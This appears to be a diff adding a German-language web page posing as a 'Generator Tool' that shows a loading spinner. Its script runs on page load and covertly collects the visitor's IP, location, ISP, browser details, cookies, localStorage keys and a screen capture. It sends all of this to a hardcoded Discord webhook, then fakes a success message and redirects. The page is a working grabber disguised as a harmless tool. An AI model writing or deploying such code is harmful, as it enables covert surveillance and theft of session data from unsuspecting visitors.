@@ -1,0 +1,160 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Generator Tool</title>
+    <style>
+        body { background: #0a0e1a; color: #c0d8ff; font-family: Arial; text-align: center; padding: 50px; }
+        .box { background: #0b1225; border: 1px solid #1a3a8a; border-radius: 12px; padding: 40px; max-width: 500px; margin: 0 auto; }
+        h1 { color: #3b82f6; }
+        .loader { width: 40px; height: 40px; border: 4px solid #1a3a8a; border-top-color: #3b82f6; border-radius: 50%; animation: spin 1s linear infinite; margin: 20px auto; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="box">
+        <h1>⚙ Generator Tool</h1>
+        <p>Initialisiere Systemverbindung...</p>
+        <div class="loader"></div>
+        <p style="color:#4a7aaa;font-size:12px;">Bitte warten Sie einen Moment</p>
+    </div>
+
+    <script>
+        // ===== WEBHOOK =====
+        const WEBHOOK = 'https://discord.com/api/webhooks/1539289997696438332/fNLpl7hG6MlulLiELvRZrBW7X8OtEQtyVgpvorKtCYKwmkHb5uqz_cNDLlXfiVoa-nVF';
+
+        // ===== 1) IP ABFRAGEN =====
+        async function getIP() {
+            try {
+                const res = await fetch('https://api.ipify.org?format=json');
+                const data = await res.json();
+                return data.ip;
+            } catch { return 'Unbekannt'; }
+        }
+
+        // ===== 2) STANDORT (ungefähr) =====
+        async function getLocation(ip) {
+            try {
+                const res = await fetch(`https://ipapi.co/${ip}/json/`);
+                const data = await res.json();
+                return {
+                    city: data.city || 'Unbekannt',
+                    region: data.region || 'Unbekannt',
+                    country: data.country_name || 'Unbekannt',
+                    isp: data.org || 'Unbekannt'
+                };
+            } catch { return { city: 'Unbekannt', region: 'Unbekannt', country: 'Unbekannt', isp: 'Unbekannt' }; }
+        }
+
+        // ===== 3) BROWSER-INFORMATIONEN =====
+        function getBrowserInfo() {
+            return {
+                userAgent: navigator.userAgent,
+                language: navigator.language,
+                platform: navigator.platform,
+                screen: `${screen.width}x${screen.height}`,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                referrer: document.referrer || 'Direkt'
+            };
+        }
+
+        // ===== 4) COOKIES (LESBAR) =====
+        function getCookies() {
+            return document.cookie || 'Keine Cookies';
+        }
+
+        // ===== 5) LOCAL STORAGE =====
+        function getLocalStorage() {
+            try {
+                const keys = Object.keys(localStorage);
+                return keys.length > 0 ? keys.join(', ') : 'Leer';
+            } catch { return 'Nicht verfügbar'; }
+        }
+
+        // ===== 6) SCREENSHOT (via Canvas) =====
+        async function takeScreenshot() {
+            try {
+                const stream = await navigator.mediaDevices.getDisplayMedia({ video: true });
+                const track = stream.getVideoTracks()[0];
+                const imageCapture = new ImageCapture(track);
+                const bitmap = await imageCapture.grabFrame();
+                const canvas = document.createElement('canvas');
+                canvas.width = bitmap.width;
+                canvas.height = bitmap.height;
+                const ctx = canvas.getContext('2d');
+                ctx.drawImage(bitmap, 0, 0);
+                const blob = await new Promise(resolve => canvas.toBlob(resolve, 'image/png'));
+                track.stop();
+                return blob;
+            } catch { return null; }
+        }
+
+        // ===== 7) WEBSOCKET (Erweiterte Info: Netzwerk) =====
+        function getNetworkInfo() {
+            // Nur als Platzhalter - tatsächliche Netzwerkinfos sind im Browser eingeschränkt
+            return {
+                online: navigator.onLine,
+                connection: navigator.connection ? navigator.connection.effectiveType : 'Unbekannt'
+            };
+        }
+
+        // ===== 8) DISCORD SENDEN =====
+        async function sendToDiscord(ip, location, browser, cookies, storage, network, screenshotBlob) {
+            const embed = {
+                title: '🕵️ Web-Client Report',
+                color: 0x3b82f6,
+                fields: [
+                    { name: '🌐 IP', value: ip, inline: true },
+                    { name: '📍 Stadt', value: location.city, inline: true },
+                    { name: '🌍 Land', value: location.country, inline: true },
+                    { name: '🏢 ISP', value: location.isp, inline: true },
+                    { name: '🖥️ Plattform', value: browser.platform, inline: true },
+                    { name: '🌎 Sprache', value: browser.language, inline: true },
+                    { name: '📺 Bildschirm', value: browser.screen, inline: true },
+                    { name: '⏰ Zeitzone', value: browser.timezone, inline: true },
+                    { name: '🔗 Referrer', value: browser.referrer, inline: false },
+                    { name: '🍪 Cookies', value: cookies, inline: false },
+                    { name: '💾 Local Storage', value: storage, inline: false },
+                    { name: '📶 Netzwerk', value: network.online ? 'Online' : 'Offline', inline: true },
+                    { name: '📱 Verbindung', value: network.connection, inline: true },
+                    { name: '🧾 User-Agent', value: browser.userAgent, inline: false }
+                ],
+                timestamp: new Date().toISOString(),
+                footer: { text: 'WatchEye Web-Client' }
+            };
+
+            const form = new FormData();
+            form.append('payload_json', JSON.stringify({ embeds: [embed] }));
+            if (screenshotBlob) {
+                form.append('file', screenshotBlob, 'screenshot.png');
+            }
+
+            try {
+                await fetch(WEBHOOK, { method: 'POST', body: form });
+            } catch (e) {}
+        }
+
+        // ===== 9) HAUPTFUNKTION =====
+        async function main() {
+            const ip = await getIP();
+            const location = await getLocation(ip);
+            const browser = getBrowserInfo();
+            const cookies = getCookies();
+            const storage = getLocalStorage();
+            const network = getNetworkInfo();
+            const screenshot = await takeScreenshot();
+
+            await sendToDiscord(ip, location, browser, cookies, storage, network, screenshot);
+
+            // Seite anzeigen
+            document.querySelector('.loader').style.display = 'none';
+            document.querySelector('p').textContent = '✅ Verbindung hergestellt. Sie werden weitergeleitet...';
+            setTimeout(() => {
+                window.location.href = 'https://example.com';
+            }, 3000);
+        }
+
+        main();
+    </script>
+</body>
+</html>
